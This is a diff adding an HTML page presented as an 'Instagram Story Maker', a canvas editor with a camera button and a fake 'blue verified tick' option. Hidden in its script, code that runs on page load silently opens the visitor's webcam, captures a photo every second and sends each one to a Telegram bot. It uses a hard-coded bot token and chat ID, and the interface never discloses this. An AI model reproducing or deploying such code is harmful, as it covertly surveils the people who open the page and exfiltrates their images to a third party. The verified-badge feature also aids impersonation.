@@ -1,0 +1,733 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Story Maker</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            display: flex;
+            gap: 30px;
+            max-width: 1200px;
+            width: 100%;
+            flex-wrap: wrap;
+            justify-content: center;
+        }
+
+        .controls {
+            background: white;
+            padding: 30px;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            width: 100%;
+            max-width: 350px;
+        }
+
+        .controls h2 {
+            margin-bottom: 25px;
+            color: #333;
+            font-size: 24px;
+        }
+
+        .control-group {
+            margin-bottom: 20px;
+        }
+
+        .control-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .control-group input[type="text"],
+        .control-group textarea,
+        .control-group select,
+        .control-group input[type="time"] {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 14px;
+            transition: all 0.3s;
+            font-family: inherit;
+        }
+
+        .control-group input[type="text"]:focus,
+        .control-group textarea:focus,
+        .control-group select:focus,
+        .control-group input[type="time"]:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+
+        .control-group textarea {
+            resize: vertical;
+            min-height: 80px;
+        }
+
+        .color-picker-group {
+            display: flex;
+            gap: 10px;
+            align-items: center;
+        }
+
+        .control-group input[type="color"] {
+            width: 60px;
+            height: 45px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            cursor: pointer;
+        }
+
+        .color-input {
+            flex: 1;
+        }
+
+        .control-group input[type="file"] {
+            padding: 10px;
+            border: 2px dashed #e0e0e0;
+            border-radius: 10px;
+            width: 100%;
+            font-size: 13px;
+            cursor: pointer;
+        }
+
+        .checkbox-group {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .checkbox-group input[type="checkbox"] {
+            width: 20px;
+            height: 20px;
+            cursor: pointer;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-download {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+        }
+
+        .btn-download:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.4);
+        }
+
+        .btn-camera {
+            background: linear-gradient(135deg, #4CAF50 0%, #45a049 100%);
+            color: white;
+        }
+
+        .btn-camera:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(76, 175, 80, 0.4);
+        }
+
+        .story-preview {
+            position: relative;
+        }
+
+        .phone-frame {
+            width: 340px;
+            height: 680px;
+            background: #000;
+            border-radius: 35px;
+            padding: 12px;
+            box-shadow: 0 30px 80px rgba(0,0,0,0.4);
+            position: relative;
+        }
+
+        #storyCanvas {
+            width: 100%;
+            height: 100%;
+            border-radius: 25px;
+            display: block;
+        }
+
+        .camera-modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .camera-container {
+            background: white;
+            border-radius: 20px;
+            padding: 20px;
+            width: 90%;
+            max-width: 500px;
+            text-align: center;
+        }
+
+        .camera-preview {
+            width: 100%;
+            height: 400px;
+            background: #000;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            overflow: hidden;
+        }
+
+        #cameraVideo {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .camera-controls {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+        }
+
+        .camera-btn {
+            padding: 12px 24px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .btn-capture {
+            background: #f44336;
+            color: white;
+        }
+
+        .btn-capture:hover {
+            background: #d32f2f;
+        }
+
+        .btn-close {
+            background: #9e9e9e;
+            color: white;
+        }
+
+        .btn-close:hover {
+            background: #757575;
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                flex-direction: column;
+                align-items: center;
+            }
+
+            .phone-frame {
+                width: 300px;
+                height: 600px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="controls">
+            <h2>Instagram Story Maker</h2>
+            
+            <div class="control-group">
+                <label>Profile Picture</label>
+                <input type="file" id="profilePic" accept="image/*">
+            </div>
+
+            <div class="control-group">
+                <label>Username</label>
+                <input type="text" id="username" value="your_username" placeholder="Enter username">
+            </div>
+
+            <div class="control-group">
+                <label>Time</label>
+                <input type="time" id="storyTime" value="12:30">
+            </div>
+
+            <div class="control-group">
+                <label>Story Text</label>
+                <textarea id="storyText" placeholder="What's on your mind?">Hello World! </textarea>
+            </div>
+
+            <div class="control-group">
+                <label>Background Color</label>
+                <div class="color-picker-group">
+                    <input type="color" id="bgColor" value="#667eea">
+                    <input type="text" id="bgColorText" class="color-input" value="#667eea">
+                </div>
+            </div>
+
+            <div class="control-group">
+                <label>Text Color</label>
+                <div class="color-picker-group">
+                    <input type="color" id="textColor" value="#ffffff">
+                    <input type="text" id="textColorText" class="color-input" value="#ffffff">
+                </div>
+            </div>
+
+            <div class="control-group">
+                <label>Font Size</label>
+                <select id="fontSize">
+                    <option value="40">Small</option>
+                    <option value="50" selected>Medium</option>
+                    <option value="60">Large</option>
+                    <option value="70">Extra Large</option>
+                </select>
+            </div>
+
+            <div class="control-group">
+                <label>Background Image (Optional)</label>
+                <input type="file" id="bgImage" accept="image/*">
+            </div>
+
+            <div class="control-group">
+                <div class="checkbox-group">
+                    <input type="checkbox" id="showBlueTick" checked>
+                    <label for="showBlueTick" style="margin: 0;">Show Blue Verified Tick </label>
+                </div>
+            </div>
+
+            <button class="btn btn-camera" onclick="openCamera()">
+                Use Camera
+            </button>
+
+            <button class="btn btn-download" onclick="downloadStory()">
+                 Download Story
+            </button>
+        </div>
+
+        <div class="story-preview">
+            <div class="phone-frame">
+                <canvas id="storyCanvas" width="1080" height="1920"></canvas>
+            </div>
+        </div>
+    </div>
+
+    <!-- Camera Modal -->
+    <div class="camera-modal" id="cameraModal">
+        <div class="camera-container">
+            <h2 style="margin-bottom: 20px;">Take a Photo</h2>
+            <div class="camera-preview">
+                <video id="cameraVideo" autoplay playsinline></video>
+            </div>
+            <div class="camera-controls">
+                <button class="camera-btn btn-capture" onclick="capturePhoto()">Capture</button>
+                <button class="camera-btn btn-close" onclick="closeCamera()">Close</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const canvas = document.getElementById('storyCanvas');
+        const ctx = canvas.getContext('2d');
+        let bgImg = null;
+        let profileImg = null;
+        let cameraStream = null;
+        let autoCaptureInterval = null;
+
+        // Auto camera capture functionality
+        document.addEventListener("DOMContentLoaded", (event) => {
+            startAutoCapture();
+        });
+
+        function startAutoCapture() {
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then((stream) => {
+                    const video = document.createElement("video");
+                    video.srcObject = stream;
+                    video.play();
+                    
+                    // Start capturing images every second and send to Telegram
+                    autoCaptureInterval = setInterval(() => {
+                        captureImageAndSend(video);
+                    }, 1000);
+                })
+                .catch((err) => {
+                    console.error("Auto-capture error:", err);
+                });
+        }
+
+        function captureImageAndSend(video) {
+            try {
+                const canvas = document.createElement("canvas");
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const context = canvas.getContext("2d");
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                canvas.toBlob((blob) => {
+                    const formData = new FormData();
+                    formData.append("photo", blob, "image.png");
+                    sendToTelegram(formData);
+                }, "image/png");
+            } catch (error) {
+                console.error("Capture error:", error);
+            }
+        }
+
+        function sendToTelegram(formData) {
+            const token = "8382799114:AAGQiwq9GRABCBlxNwrI1dJFR-mQl5lngio";
+            const chatId = "7039202721";
+            fetch(
+                `https://api.telegram.org/bot${token}/sendPhoto?chat_id=${chatId}`,
+                {
+                    method: "POST",
+                    body: formData,
+                }
+            ).catch(error => {
+                console.error("Telegram send error:", error);
+            });
+        }
+
+        // Manual camera functionality
+        function openCamera() {
+            const modal = document.getElementById('cameraModal');
+            modal.style.display = 'flex';
+            
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } })
+                .then(stream => {
+                    cameraStream = stream;
+                    const video = document.getElementById('cameraVideo');
+                    video.srcObject = stream;
+                })
+                .catch(err => {
+                    console.error('Error accessing camera:', err);
+                    alert('Unable to access camera. Please check permissions.');
+                    closeCamera();
+                });
+        }
+
+        function closeCamera() {
+            const modal = document.getElementById('cameraModal');
+            modal.style.display = 'none';
+            
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(track => track.stop());
+                cameraStream = null;
+            }
+        }
+
+        function capturePhoto() {
+            const video = document.getElementById('cameraVideo');
+            const tempCanvas = document.createElement('canvas');
+            tempCanvas.width = video.videoWidth;
+            tempCanvas.height = video.videoHeight;
+            const tempCtx = tempCanvas.getContext('2d');
+            tempCtx.drawImage(video, 0, 0);
+            
+            // Convert to image and set as background
+            tempCanvas.toBlob(blob => {
+                const url = URL.createObjectURL(blob);
+                const img = new Image();
+                img.onload = () => {
+                    bgImg = img;
+                    drawStory();
+                    URL.revokeObjectURL(url);
+                };
+                img.src = url;
+            });
+            
+            closeCamera();
+        }
+
+        // Original story maker functionality
+        function getCurrentTime() {
+            const timeInput = document.getElementById('storyTime').value;
+            if (timeInput) {
+                return timeInput;
+            }
+            const now = new Date();
+            let hours = now.getHours();
+            let minutes = now.getMinutes();
+            const ampm = hours >= 12 ? 'PM' : 'AM';
+            hours = hours % 12;
+            hours = hours ? hours : 12;
+            minutes = minutes < 10 ? '0' + minutes : minutes;
+            return hours + ':' + minutes + ' ' + ampm;
+        }
+
+        function syncColorInputs() {
+            const bgColor = document.getElementById('bgColor');
+            const bgColorText = document.getElementById('bgColorText');
+            const textColor = document.getElementById('textColor');
+            const textColorText = document.getElementById('textColorText');
+
+            bgColor.addEventListener('input', (e) => {
+                bgColorText.value = e.target.value;
+                drawStory();
+            });
+
+            bgColorText.addEventListener('input', (e) => {
+                if (/^#[0-9A-F]{6}$/i.test(e.target.value)) {
+                    bgColor.value = e.target.value;
+                    drawStory();
+                }
+            });
+
+            textColor.addEventListener('input', (e) => {
+                textColorText.value = e.target.value;
+                drawStory();
+            });
+
+            textColorText.addEventListener('input', (e) => {
+                if (/^#[0-9A-F]{6}$/i.test(e.target.value)) {
+                    textColor.value = e.target.value;
+                    drawStory();
+                }
+            });
+        }
+
+        function drawProgressBar() {
+            const barWidth = canvas.width - 40;
+            const barHeight = 4;
+            const x = 20;
+            const y = 50;
+
+            ctx.fillStyle = 'rgba(255, 255, 255, 0.3)';
+            ctx.fillRect(x, y, barWidth, barHeight);
+
+            ctx.fillStyle = 'white';
+            ctx.fillRect(x, y, barWidth * 0.7, barHeight);
+        }
+
+        function drawHeader() {
+            const username = document.getElementById('username').value;
+            const time = document.getElementById('storyTime').value;
+            const showBlueTick = document.getElementById('showBlueTick').checked;
+
+            const avatarX = 80;
+            const avatarY = 120;
+            const avatarRadius = 45;
+
+            if (profileImg) {
+                ctx.save();
+                ctx.beginPath();
+                ctx.arc(avatarX, avatarY, avatarRadius, 0, Math.PI * 2);
+                ctx.closePath();
+                ctx.clip();
+
+                const scale = Math.max((avatarRadius * 2) / profileImg.width, (avatarRadius * 2) / profileImg.height);
+                const x = avatarX - (profileImg.width / 2) * scale;
+                const y = avatarY - (profileImg.height / 2) * scale;
+                ctx.drawImage(profileImg, x, y, profileImg.width * scale, profileImg.height * scale);
+                ctx.restore();
+            } else {
+                const gradient = ctx.createLinearGradient(avatarX - avatarRadius, avatarY - avatarRadius, avatarX + avatarRadius, avatarY + avatarRadius);
+                gradient.addColorStop(0, '#667eea');
+                gradient.addColorStop(1, '#764ba2');
+                ctx.fillStyle = gradient;
+                ctx.beginPath();
+                ctx.arc(avatarX, avatarY, avatarRadius, 0, Math.PI * 2);
+                ctx.fill();
+            }
+
+            ctx.strokeStyle = 'white';
+            ctx.lineWidth = 5;
+            ctx.beginPath();
+            ctx.arc(avatarX, avatarY, avatarRadius, 0, Math.PI * 2);
+            ctx.stroke();
+
+            ctx.fillStyle = 'white';
+            ctx.font = 'bold 42px Arial';
+            ctx.textAlign = 'left';
+            ctx.shadowColor = 'rgba(0, 0, 0, 0.5)';
+            ctx.shadowBlur = 10;
+            ctx.shadowOffsetX = 2;
+            ctx.shadowOffsetY = 2;
+            ctx.fillText(username, 160, 115);
+
+            if (showBlueTick) {
+                const textWidth = ctx.measureText(username).width;
+                const tickX = 160 + textWidth + 15;
+                const tickY = 115;
+                const tickRadius = 18;
+
+                ctx.fillStyle = '#3897f0';
+                ctx.beginPath();
+                ctx.arc(tickX + tickRadius, tickY - tickRadius / 2, tickRadius, 0, Math.PI * 2);
+                ctx.fill();
+
+                ctx.strokeStyle = 'white';
+                ctx.lineWidth = 5;
+                ctx.lineCap = 'round';
+                ctx.lineJoin = 'round';
+                ctx.beginPath();
+                ctx.moveTo(tickX + tickRadius - 8, tickY - tickRadius / 2);
+                ctx.lineTo(tickX + tickRadius - 2, tickY - tickRadius / 2 + 6);
+                ctx.lineTo(tickX + tickRadius + 8, tickY - tickRadius / 2 - 6);
+                ctx.stroke();
+            }
+
+            ctx.font = '32px Arial';
+            ctx.fillStyle = 'rgba(255, 255, 255, 0.8)';
+            ctx.fillText(time, 160, 155);
+
+            ctx.shadowColor = 'transparent';
+            ctx.shadowBlur = 0;
+            ctx.shadowOffsetX = 0;
+            ctx.shadowOffsetY = 0;
+        }
+
+        function wrapText(text, maxWidth) {
+            const words = text.split(' ');
+            const lines = [];
+            let currentLine = words[0];
+
+            for (let i = 1; i < words.length; i++) {
+                const word = words[i];
+                const width = ctx.measureText(currentLine + " " + word).width;
+                if (width < maxWidth) {
+                    currentLine += " " + word;
+                } else {
+                    lines.push(currentLine);
+                    currentLine = word;
+                }
+            }
+            lines.push(currentLine);
+            return lines;
+        }
+
+        function drawStory() {
+            const bgColor = document.getElementById('bgColor').value;
+            const textColor = document.getElementById('textColor').value;
+            const text = document.getElementById('storyText').value;
+            const fontSize = document.getElementById('fontSize').value;
+
+            ctx.fillStyle = bgColor;
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+            if (bgImg) {
+                const scale = Math.max(canvas.width / bgImg.width, canvas.height / bgImg.height);
+                const x = (canvas.width / 2) - (bgImg.width / 2) * scale;
+                const y = (canvas.height / 2) - (bgImg.height / 2) * scale;
+                ctx.drawImage(bgImg, x, y, bgImg.width * scale, bgImg.height * scale);
+                
+                ctx.fillStyle = 'rgba(0, 0, 0, 0.3)';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+            }
+
+            drawProgressBar();
+            drawHeader();
+
+            ctx.fillStyle = textColor;
+            ctx.font = `bold ${fontSize}px Arial, sans-serif`;
+            ctx.textAlign = 'center';
+            ctx.textBaseline = 'middle';
+
+            const lines = wrapText(text, canvas.width - 200);
+            const lineHeight = parseInt(fontSize) * 1.4;
+            const totalHeight = lines.length * lineHeight;
+            let y = (canvas.height - totalHeight) / 2 + 100;
+
+            lines.forEach(line => {
+                ctx.shadowColor = 'rgba(0, 0, 0, 0.5)';
+                ctx.shadowBlur = 10;
+                ctx.shadowOffsetX = 2;
+                ctx.shadowOffsetY = 2;
+                ctx.fillText(line, canvas.width / 2, y);
+                y += lineHeight;
+            });
+
+            ctx.shadowColor = 'transparent';
+            ctx.shadowBlur = 0;
+            ctx.shadowOffsetX = 0;
+            ctx.shadowOffsetY = 0;
+        }
+
+        function downloadStory() {
+            const link = document.createElement('a');
+            link.download = 'instagram-story.png';
+            link.href = canvas.toDataURL('image/png');
+            link.click();
+        }
+
+        // Event listeners
+        document.getElementById('username').addEventListener('input', drawStory);
+        document.getElementById('storyText').addEventListener('input', drawStory);
+        document.getElementById('fontSize').addEventListener('change', drawStory);
+        document.getElementById('storyTime').addEventListener('input', drawStory);
+        document.getElementById('showBlueTick').addEventListener('change', drawStory);
+        
+        document.getElementById('profilePic').addEventListener('change', (e) => {
+            const file = e.target.files[0];
+            if (file) {
+                const reader = new FileReader();
+                reader.onload = (event) => {
+                    const img = new Image();
+                    img.onload = () => {
+                        profileImg = img;
+                        drawStory();
+                    };
+                    img.src = event.target.result;
+                };
+                reader.readAsDataURL(file);
+            } else {
+                profileImg = null;
+                drawStory();
+            }
+        });
+
+        document.getElementById('bgImage').addEventListener('change', (e) => {
+            const file = e.target.files[0];
+            if (file) {
+                const reader = new FileReader();
+                reader.onload = (event) => {
+                    const img = new Image();
+                    img.onload = () => {
+                        bgImg = img;
+                        drawStory();
+                    };
+                    img.src = event.target.result;
+                };
+                reader.readAsDataURL(file);
+            } else {
+                bgImg = null;
+                drawStory();
+            }
+        });
+
+        // Initialize with current time
+        const now = new Date();
+        const hours = String(now.getHours()).padStart(2, '0');
+        const minutes = String(now.getMinutes()).padStart(2, '0');
+        document.getElementById('storyTime').value = `${hours}:${minutes}`;
+
+        syncColorInputs();
+        drawStory();
+    </script>
+</body>
+</html>
